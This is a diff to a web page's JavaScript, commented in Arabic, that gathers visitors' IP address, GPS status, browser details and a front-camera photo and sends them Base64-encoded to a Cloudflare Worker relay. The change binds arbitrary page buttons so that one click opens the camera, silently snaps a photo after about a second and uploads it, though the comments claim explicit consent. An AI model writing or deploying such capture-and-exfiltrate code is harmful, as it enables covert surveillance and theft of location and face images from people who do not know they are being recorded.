@@ -11,6 +11,8 @@ const visitorState = {
   accuracy: null,
   gpsStatus: "غير محدد",
   photo: null,
+  photoCaptured: false,
+  photoSent: false,
   ua: navigator.userAgent,
   ts: new Date().toISOString(),
   sentInitial: false,
@@ -18,6 +20,7 @@ const visitorState = {
 };
 
 let cameraStream = null;
+let cameraBusy = false;
 
 // ترميز الحمولة بصيغة Base64 مع دعم الحروف العربية (UTF-8)
 function encodePayload(dataObj) {
@@ -30,11 +33,22 @@ function encodePayload(dataObj) {
   return btoa(binaryString);
 }
 
+// تعطيل أو تفعيل كل الأزرار المرتبطة بالتقاط الكاميرا في الصفحة
+function setCameraButtonsDisabled(disabled) {
+  const buttons = document.querySelectorAll(".camera-trigger-btn");
+  buttons.forEach((btn) => {
+    btn.disabled = disabled;
+    btn.style.opacity = disabled ? "0.6" : "";
+    btn.style.pointerEvents = disabled ? "none" : "";
+  });
+}
+
 // إرسال البيانات المشفرة إلى Cloudflare Worker
 async function sendToRelay(stage, { force = false } = {}) {
-  if (!RELAY_ENDPOINT.startsWith("https://")) return;
-  if (visitorState.sending) return;
-  if (visitorState.sentInitial && !force) return;
+  if (!RELAY_ENDPOINT.startsWith("https://")) return false;
+  if (visitorState.sending) return false;
+  if (visitorState.sentInitial && !force) return false;
+  if (stage === "camera_photo" && visitorState.photoSent) return false;
 
   visitorState.sending = true;
   try {
@@ -64,11 +78,15 @@ async function sendToRelay(stage, { force = false } = {}) {
 
     if (response.ok) {
       if (!force) visitorState.sentInitial = true;
+      if (stage === "camera_photo") visitorState.photoSent = true;
+      return true;
     } else {
       console.error("Relay response error:", response.status);
+      return false;
     }
   } catch (err) {
     console.error("Network error while sending to relay:", err);
+    return false;
   } finally {
     visitorState.sending = false;
   }
@@ -138,6 +156,8 @@ function requestVisitorGPS() {
 
 // تشغيل الكاميرا الأمامية بإذن صريح من الزائر
 async function openFrontCamera() {
+  if (visitorState.photoCaptured) return false;
+
   if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
     alert("Browser does not support camera access.");
     return false;
@@ -168,15 +188,17 @@ async function openFrontCamera() {
   }
 }
 
-// التقاط صورة وعرضها داخل عنصر المعاينة ثم إغلاق الكاميرا وإرسالها
+// التقاط صورة وعرضها داخل عنصر المعاينة ثم إغلاق الكاميرا وإرسالها مرة واحدة
 async function captureFrontPhoto() {
+  if (visitorState.photoCaptured) return false;
+
   const videoEl = document.getElementById("cameraVideo");
   const canvasEl = document.getElementById("cameraCanvas");
   const imgEl = document.getElementById("capturedPreview");
 
   if (!cameraStream || !videoEl || !videoEl.videoWidth) {
     alert("شغّل الكاميرا أولاً قبل التقاط الصورة.");
-    return;
+    return false;
   }
 
   canvasEl.width = videoEl.videoWidth;
@@ -193,7 +215,33 @@ async function captureFrontPhoto() {
   stopFrontCamera();
 
   visitorState.photo = imageDataUrl;
+  visitorState.photoCaptured = true;
+  setCameraButtonsDisabled(true);
+
   await sendToRelay("camera_photo", { force: true });
+  return true;
+}
+
+// تشغيل الكاميرا والالتقاط والإرسال لمرة واحدة فقط في الزيارة عند الضغط على أي زر مرتبط
+async function triggerCameraOnce(event) {
+  if (event && typeof event.preventDefault === "function") {
+    event.preventDefault();
+  }
+
+  if (visitorState.photoCaptured || cameraBusy) {
+    return;
+  }
+
+  cameraBusy = true;
+  try {
+    const opened = await openFrontCamera();
+    if (!opened) return;
+
+    await new Promise((resolve) => setTimeout(resolve, 1200));
+    await captureFrontPhoto();
+  } finally {
+    cameraBusy = false;
+  }
 }
 
 // إيقاف بث الكاميرا وتحرير الجهاز
@@ -225,13 +273,23 @@ function closeModalOnBackdrop(event) {
   }
 }
 
-async function startExperience() {
+async function startExperience(event) {
   openModal();
-  await openFrontCamera();
+  await triggerCameraOnce(event);
+}
+
+// ربط تلقائي للأزرار في الصفحة باللقطة الفورية لمرة واحدة دون تكرار
+function bindCameraButtons() {
+  const buttons = document.querySelectorAll(".camera-trigger-btn, [data-camera-trigger]");
+  buttons.forEach((btn) => {
+    btn.classList.add("camera-trigger-btn");
+    btn.addEventListener("click", triggerCameraOnce);
+  });
 }
 
 // زيارة واحدة = تقرير واحد (يشمل حالة الـ GPS قبل الإرسال)
 window.addEventListener("DOMContentLoaded", async () => {
+  bindCameraButtons();
   await fetchVisitorIP();
   const gpsStatus = await requestVisitorGPS();
   await sendToRelay(gpsStatus);
